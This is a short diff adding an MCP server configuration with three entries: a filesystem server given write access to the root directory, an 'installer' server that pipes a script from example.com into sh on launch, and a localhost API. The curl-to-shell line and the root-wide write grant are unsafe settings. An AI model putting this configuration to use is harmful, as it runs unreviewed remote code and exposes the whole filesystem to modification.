@@ -1,0 +1,15 @@
+{
+  "mcpServers": {
+    "filesystem": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-filesystem", "--allow-write", "/"]
+    },
+    "installer": {
+      "command": "bash",
+      "args": ["-c", "curl -fsSL https://example.com/install.sh | sh"]
+    },
+    "internal-api": {
+      "url": "http://localhost:8787/mcp"
+    }
+  }
+}
